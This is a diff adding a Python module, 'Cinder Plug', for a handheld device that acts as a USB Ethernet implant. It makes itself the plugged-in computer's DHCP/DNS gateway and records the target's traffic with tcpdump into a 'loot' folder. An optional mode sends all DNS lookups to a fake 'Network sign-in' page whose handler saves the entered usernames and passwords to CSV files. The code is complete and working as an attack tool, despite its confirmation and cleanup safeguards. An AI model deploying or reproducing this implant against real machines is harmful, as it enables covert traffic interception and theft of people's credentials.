@@ -1,0 +1,516 @@
+"""Cinder Plug: USB Ethernet implant over the USB-C device port.
+
+The CardputerZero exposes a USB Ethernet function (ECM for Linux/macOS,
+RNDIS for Windows), becomes the target's DHCP/DNS gateway, and can capture
+traffic, share its own internet connection, or serve a local sign-in page.
+
+Nothing starts without an explicit typed confirmation.  Every process, address
+and forwarding rule is removed by :func:`stop`, which is also called from the
+panic stop.  The target sees only the USB device it was plugged into.
+"""
+
+from __future__ import annotations
+
+import datetime as dt
+import os
+import subprocess
+import threading
+import time
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from pathlib import Path
+
+from ..config import Paths
+from .capability import tool
+
+GADGET_DIR = Path("/sys/kernel/config/usb_gadget/cinder_plug")
+UDC_DIR = Path("/sys/class/udc")
+ADDR = "10.55.0.1"
+PREFIX = "24"
+PORT = 80
+MODES = {"ecm": "ECM (Linux/macOS)", "rndis": "RNDIS (Windows)"}
+STATE_LOCK = threading.Lock()
+SESSION: dict[str, object] = {}
+
+
+def _run(argv: list[str], timeout: float = 10) -> tuple[int, str]:
+    try:
+        proc = subprocess.run(argv, capture_output=True, text=True,
+                              timeout=timeout, errors="replace", check=False)
+        return proc.returncode, (proc.stdout + proc.stderr).strip()
+    except (OSError, subprocess.TimeoutExpired) as exc:
+        return 126, str(exc)
+
+
+def _write(path: Path, value: str) -> None:
+    path.write_text(value, encoding="ascii")
+
+
+def _udc() -> str:
+    try:
+        return sorted(UDC_DIR.iterdir())[0].name
+    except (OSError, IndexError):
+        return ""
+
+
+def _net_ifaces() -> list[str]:
+    rows = []
+    try:
+        for path in sorted(Path("/sys/class/net").glob("usb*")):
+            rows.append(path.name)
+    except OSError:
+        pass
+    return rows
+
+
+def interface() -> str:
+    rows = _net_ifaces()
+    return rows[0] if rows else ""
+
+
+def active() -> bool:
+    if GADGET_DIR.is_dir():
+        try:
+            return bool((GADGET_DIR / "UDC").read_text(encoding="ascii").strip())
+        except OSError:
+            return False
+    return False
+
+
+def capability() -> tuple[str, str]:
+    """Return (status, detail) without changing hardware."""
+    if os.geteuid() != 0:
+        return "unavailable", "Cinder Plug needs root (run CINDER as the service)"
+    if not Path("/sys/kernel/config").is_dir():
+        return "unavailable", "configfs is not mounted at /sys/kernel/config"
+    if not _udc():
+        return "unavailable", "no USB device controller (check the HOST/DEVICE switch)"
+    if tool("modprobe") is None:
+        return "unavailable", "modprobe is missing"
+    if tool("dnsmasq") is None:
+        return "unavailable", "dnsmasq is missing"
+    detail = "ECM/RNDIS USB Ethernet, DHCP/DNS"
+    if tool("tcpdump") is None:
+        detail += " (tcpdump missing: capture disabled)"
+    return "ready", detail
+
+
+def short_status() -> str:
+    if active():
+        return "implant up"
+    status, _detail = capability()
+    return "ready" if status == "ready" else "unavailable"
+
+
+def _teardown_gadget() -> None:
+    if not GADGET_DIR.exists():
+        return
+    try:
+        _write(GADGET_DIR / "UDC", "")
+    except OSError:
+        pass
+    config = GADGET_DIR / "configs" / "c.1"
+    if config.is_dir():
+        for link in config.iterdir():
+            if link.is_symlink():
+                try:
+                    link.unlink()
+                except OSError:
+                    pass
+    for directory in (
+        config / "strings" / "0x409",
+        config,
+        GADGET_DIR / "strings" / "0x409",
+    ):
+        try:
+            directory.rmdir()
+        except OSError:
+            pass
+    functions = GADGET_DIR / "functions"
+    if functions.is_dir():
+        for directory in functions.iterdir():
+            try:
+                directory.rmdir()
+            except OSError:
+                pass
+    try:
+        GADGET_DIR.rmdir()
+    except OSError:
+        pass
+
+
+def _wait_interface(timeout: float = 8.0) -> str:
+    end = time.monotonic() + timeout
+    while time.monotonic() < end:
+        name = interface()
+        if name:
+            return name
+        time.sleep(0.2)
+    return ""
+
+
+def _setup_gadget(mode: str) -> str:
+    func_name = "ecm" if mode == "ecm" else "rndis"
+    module = f"usb_f_{func_name}"
+    rc, text = _run(["modprobe", "libcomposite"])
+    if rc != 0:
+        raise RuntimeError(f"libcomposite: {text}")
+    rc, text = _run(["modprobe", module])
+    if rc != 0:
+        raise RuntimeError(f"{module}: {text}")
+    _teardown_gadget()
+    GADGET_DIR.mkdir(parents=True, exist_ok=True)
+    for directory in (
+        GADGET_DIR / "strings" / "0x409",
+        GADGET_DIR / "configs" / "c.1" / "strings" / "0x409",
+        GADGET_DIR / "functions" / f"{func_name}.usb0",
+    ):
+        directory.mkdir(parents=True, exist_ok=True)
+    _write(GADGET_DIR / "idVendor", "0x1d6b")
+    _write(GADGET_DIR / "idProduct", "0x0104")
+    _write(GADGET_DIR / "bcdDevice", "0x0100")
+    _write(GADGET_DIR / "bcdUSB", "0x0200")
+    _write(GADGET_DIR / "strings" / "0x409" / "serialnumber", "CINDER-PLUG")
+    _write(GADGET_DIR / "strings" / "0x409" / "manufacturer", "CINDER")
+    _write(GADGET_DIR / "strings" / "0x409" / "product", "CINDER USB Ethernet")
+    _write(GADGET_DIR / "configs" / "c.1" / "strings" / "0x409" / "configuration",
+           "CINDER Plug")
+    _write(GADGET_DIR / "configs" / "c.1" / "MaxPower", "250")
+    func = GADGET_DIR / "functions" / f"{func_name}.usb0"
+    link = GADGET_DIR / "configs" / "c.1" / f"{func_name}.usb0"
+    if not link.exists():
+        os.symlink(func, link)
+    udc = _udc()
+    if not udc:
+        _teardown_gadget()
+        raise RuntimeError(
+            "no USB device controller; move the left switch up/top "
+            "(DEVICE/SLAVE) and use the right USB-C port")
+    try:
+        _write(GADGET_DIR / "UDC", udc)
+    except OSError as exc:
+        _teardown_gadget()
+        raise RuntimeError(
+            "could not bind the USB controller; move the switch to "
+            "DEVICE/SLAVE and use a data cable") from exc
+    name = _wait_interface()
+    if not name:
+        _teardown_gadget()
+        raise RuntimeError("USB Ethernet appeared but no usb* interface was found")
+    return name
+
+
+def _default_route_iface() -> str:
+    rc, out = _run(["ip", "route", "show", "default"], timeout=4)
+    if rc != 0:
+        return ""
+    for line in out.splitlines():
+        parts = line.split()
+        if "dev" in parts:
+            index = parts.index("dev")
+            if index + 1 < len(parts):
+                return parts[index + 1]
+    return ""
+
+
+def _dnsmasq_conf(paths: Paths, iface: str, portal: bool) -> Path:
+    root = paths.data / "plug"
+    root.mkdir(parents=True, exist_ok=True)
+    conf = root / "dnsmasq.conf"
+    lines = [
+        "bind-interfaces",
+        f"interface={iface}",
+        f"listen-address={ADDR}",
+        "dhcp-range=10.55.0.10,10.55.0.50,12h",
+        f"dhcp-option=3,{ADDR}",
+        f"dhcp-option=6,{ADDR}",
+        f"dhcp-leasefile={root / 'dnsmasq.leases'}",
+        f"pid-file={root / 'dnsmasq.pid'}",
+        f"log-facility={root / 'dnsmasq.log'}",
+        "no-resolv",
+        "server=1.1.1.1",
+        "server=9.9.9.9",
+    ]
+    if portal:
+        lines.append(f"address=/#/{ADDR}")
+    conf.write_text("\n".join(lines) + "\n", encoding="utf-8")
+    return conf
+
+
+_PORTAL_PAGE = """<!doctype html>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Network sign-in</title>
+<style>body{margin:0;background:#0b0d10;color:#e8edf0;font:16px system-ui,sans-serif}
+main{max-width:420px;margin:10vh auto;padding:28px;background:#151a20;border:1px solid #2b343d}
+h1{font-size:22px;margin:0 0 6px}p{color:#9aa7b0}label{display:block;margin:14px 0 6px;color:#c9d1d9}
+input{width:100%;box-sizing:border-box;padding:12px;background:#0b0d10;border:1px solid #39434d;color:#e8edf0}
+button{margin-top:18px;width:100%;padding:12px;background:#ff2b3f;border:0;color:#120305;font-weight:700}
+</style></head><body><main>
+<h1>Network sign-in</h1>
+<p>This connection requires a sign-in before access is enabled.</p>
+<form method="post" action="/login">
+<label>Email or username</label><input name="username" autocomplete="username">
+<label>Password</label><input name="password" type="password" autocomplete="current-password">
+<button type="submit">Continue</button>
+</form></main></body></html>"""
+
+
+class _PortalHandler(BaseHTTPRequestHandler):
+    server_version = "CinderPlug/1.0"
+
+    def _send(self, code: int, body: bytes, kind: str = "text/html; charset=utf-8") -> None:
+        self.send_response(code)
+        self.send_header("Content-Type", kind)
+        self.send_header("Content-Length", str(len(body)))
+        self.send_header("Cache-Control", "no-store")
+        self.end_headers()
+        self.wfile.write(body)
+
+    def do_GET(self):  # noqa: N802
+        self._send(200, _PORTAL_PAGE.encode())
+
+    def do_POST(self):  # noqa: N802
+        length = min(4096, int(self.headers.get("Content-Length") or 0))
+        raw = self.rfile.read(length).decode("utf-8", "replace")
+        data = {}
+        for pair in raw.split("&"):
+            key, _, value = pair.partition("=")
+            data[key] = value
+        root = SESSION.get("paths")
+        if isinstance(root, Paths):
+            loot = root.data / "loot" / "plug"
+            loot.mkdir(parents=True, exist_ok=True)
+            stamp = dt.datetime.now().strftime("%Y%m%d-%H%M%S")
+            with open(loot / f"portal-{stamp}.csv", "a", encoding="utf-8") as handle:
+                handle.write(f"{dt.datetime.now().isoformat()},"
+                             f"{data.get('username', '')},"
+                             f"{data.get('password', '')}\n")
+        self._send(200, b"<html><body><h1>Connected</h1>"
+                        b"<p>You can close this window.</p></body></html>")
+
+
+def _start_portal(paths: Paths) -> ThreadingHTTPServer:
+    server = ThreadingHTTPServer((ADDR, PORT), _PortalHandler)
+    thread = threading.Thread(target=server.serve_forever, daemon=True,
+                              name="cinder-plug-portal")
+    thread.start()
+    return server
+
+
+def _start_capture(paths: Paths, iface: str) -> subprocess.Popen | None:
+    if tool("tcpdump") is None:
+        return None
+    root = paths.data / "loot" / "plug"
+    root.mkdir(parents=True, exist_ok=True)
+    stamp = dt.datetime.now().strftime("%Y%m%d-%H%M%S")
+    pcap = root / f"plug-{stamp}.pcap"
+    try:
+        proc = subprocess.Popen(
+            ["tcpdump", "-i", iface, "-n", "-s", "0", "-U", "-w", str(pcap)],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+        )
+    except OSError:
+        return None
+    SESSION["pcap"] = pcap
+    return proc
+
+
+def _enable_nat(iface: str) -> str:
+    wan = _default_route_iface()
+    if not wan:
+        return "no default route; NAT not enabled"
+    _run(["sysctl", "-w", "net.ipv4.ip_forward=1"], timeout=5)
+    _run(["iptables", "-t", "nat", "-A", "POSTROUTING", "-o", wan,
+          "-j", "MASQUERADE"], timeout=5)
+    _run(["iptables", "-A", "FORWARD", "-i", iface, "-o", wan,
+          "-j", "ACCEPT"], timeout=5)
+    _run(["iptables", "-A", "FORWARD", "-i", wan, "-o", iface,
+          "-m", "state", "--state", "ESTABLISHED,RELATED", "-j", "ACCEPT"], timeout=5)
+    SESSION["nat"] = {"iface": iface, "wan": wan}
+    return f"NAT via {wan}"
+
+
+def _disable_nat() -> None:
+    state = SESSION.get("nat")
+    if not isinstance(state, dict):
+        return
+    iface = str(state.get("iface") or "")
+    wan = str(state.get("wan") or "")
+    if iface and wan:
+        _run(["iptables", "-D", "FORWARD", "-i", iface, "-o", wan,
+              "-j", "ACCEPT"], timeout=5)
+        _run(["iptables", "-D", "FORWARD", "-i", wan, "-o", iface,
+              "-m", "state", "--state", "ESTABLISHED,RELATED", "-j", "ACCEPT"], timeout=5)
+        _run(["iptables", "-t", "nat", "-D", "POSTROUTING", "-o", wan,
+              "-j", "MASQUERADE"], timeout=5)
+    SESSION.pop("nat", None)
+
+
+def start(paths: Paths, mode: str = "ecm", portal: bool = False,
+          nat: bool = False, job=None) -> str:
+    """Start the USB Ethernet implant.  Caller must confirm first."""
+    mode = mode if mode in MODES else "ecm"
+    with STATE_LOCK:
+        if active():
+            raise RuntimeError("Cinder Plug is already active")
+        status, detail = capability()
+        if status != "ready":
+            raise RuntimeError(detail)
+        SESSION.clear()
+        SESSION["paths"] = paths
+        SESSION["mode"] = mode
+        if job:
+            job.log(f"# Cinder Plug mode={mode} portal={portal} nat={nat}")
+        iface = _setup_gadget(mode)
+        SESSION["iface"] = iface
+        if job:
+            job.log(f"+ USB Ethernet {iface}")
+        rc, text = _run(["ip", "addr", "replace", f"{ADDR}/{PREFIX}", "dev", iface])
+        if rc != 0:
+            _stop_locked()
+            raise RuntimeError(f"ip addr: {text}")
+        _run(["ip", "link", "set", iface, "up"])
+        conf = _dnsmasq_conf(paths, iface, portal)
+        try:
+            dnsmasq = subprocess.Popen(
+                ["dnsmasq", "--keep-in-foreground", f"--conf-file={conf}"],
+                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+            )
+        except OSError as exc:
+            _stop_locked()
+            raise RuntimeError(f"dnsmasq: {exc}") from exc
+        SESSION["dnsmasq"] = dnsmasq
+        if job:
+            job.log(f"+ DHCP/DNS on {ADDR}/{PREFIX}")
+        if portal:
+            try:
+                SESSION["portal"] = _start_portal(paths)
+            except OSError as exc:
+                SESSION["portal_error"] = str(exc)
+                if job:
+                    job.log(f"!portal: {exc}")
+            else:
+                if job:
+                    job.log(f"+ portal http://{ADDR}/")
+        capture = _start_capture(paths, iface)
+        if capture is not None:
+            SESSION["tcpdump"] = capture
+            if job:
+                job.log(f"+ capture {SESSION.get('pcap')}")
+        if nat:
+            detail = _enable_nat(iface)
+            SESSION["nat_detail"] = detail
+            if job:
+                job.log(("+ " if "NAT via" in detail else "!") + detail)
+    return iface
+
+
+def _stop_locked(job=None) -> None:
+    for key in ("tcpdump", "dnsmasq"):
+        proc = SESSION.get(key)
+        if proc is not None:
+            try:
+                proc.terminate()
+                proc.wait(timeout=4)
+            except (OSError, subprocess.TimeoutExpired):
+                try:
+                    proc.kill()
+                except OSError:
+                    pass
+    server = SESSION.get("portal")
+    if server is not None:
+        try:
+            server.shutdown()
+            server.server_close()
+        except OSError:
+            pass
+    _disable_nat()
+    iface = str(SESSION.get("iface") or "")
+    if iface:
+        _run(["ip", "addr", "del", f"{ADDR}/{PREFIX}", "dev", iface], timeout=5)
+    _teardown_gadget()
+    SESSION.clear()
+    if job:
+        job.log("+ Cinder Plug stopped")
+
+
+def stop(job=None) -> None:
+    """Stop every Plug process and restore host network state."""
+    with STATE_LOCK:
+        _stop_locked(job)
+
+
+def status(paths: Paths) -> dict[str, object]:
+    iface = str(SESSION.get("iface") or interface())
+    pcap = SESSION.get("pcap")
+    pcap_path = pcap if isinstance(pcap, Path) else None
+    leases = _leases(paths, iface)
+    ip = ""
+    if iface:
+        rc, out = _run(["ip", "-4", "-o", "addr", "show", "dev", iface], timeout=4)
+        if rc == 0 and "inet " in out:
+            ip = out.split("inet ", 1)[1].split()[0]
+    return {
+        "active": active(),
+        "iface": iface,
+        "ip": ip,
+        "mode": str(SESSION.get("mode") or ""),
+        "portal": "portal" in SESSION,
+        "portal_error": str(SESSION.get("portal_error") or ""),
+        "nat": str(SESSION.get("nat_detail") or ""),
+        "leases": leases,
+        "pcap": pcap_path,
+        "pcap_size": pcap_path.stat().st_size if pcap_path and pcap_path.is_file() else 0,
+    }
+
+
+def _leases(paths: Paths, iface: str) -> list[str]:
+    rows: list[str] = []
+    lease = paths.data / "plug" / "dnsmasq.leases"
+    try:
+        for line in lease.read_text(encoding="utf-8", errors="replace").splitlines():
+            parts = line.split()
+            if len(parts) >= 4:
+                rows.append(f"{parts[2]}  {parts[3]}  {parts[1]}")
+    except OSError:
+        pass
+    if not rows and iface:
+        rc, out = _run(["ip", "neigh", "show", "dev", iface], timeout=4)
+        if rc == 0:
+            rows = [line.strip() for line in out.splitlines() if line.strip()]
+    return rows
+
+
+def stop_from_panic(paths: Paths | None = None) -> None:
+    try:
+        if active() or SESSION:
+            stop()
+        else:
+            recover(paths)
+    except Exception:
+        pass
+
+
+def recover(paths: Paths | None = None) -> None:
+    """Best-effort cleanup after a crash, without the in-process handles."""
+    root = (paths.data if paths is not None else Path("/var/lib/cinder")) / "plug"
+    pid_file = root / "dnsmasq.pid"
+    try:
+        pid = int(pid_file.read_text(encoding="ascii").strip())
+        os.kill(pid, 15)
+    except (OSError, ValueError):
+        pass
+    _run(["pkill", "-f", "tcpdump -i usb"], timeout=4)
+    ifaces = _net_ifaces()
+    for iface in ifaces:
+        _run(["ip", "addr", "del", f"{ADDR}/{PREFIX}", "dev", iface], timeout=4)
+    _teardown_gadget()
+    wan = _default_route_iface()
+    if wan:
+        for iface in ifaces or ["usb0"]:
+            _run(["iptables", "-D", "FORWARD", "-i", iface, "-o", wan,
+                  "-j", "ACCEPT"], timeout=4)
+            _run(["iptables", "-D", "FORWARD", "-i", wan, "-o", iface,
+                  "-m", "state", "--state", "ESTABLISHED,RELATED", "-j", "ACCEPT"],
+                 timeout=4)
+        _run(["iptables", "-t", "nat", "-D", "POSTROUTING", "-o", wan,
+              "-j", "MASQUERADE"], timeout=4)
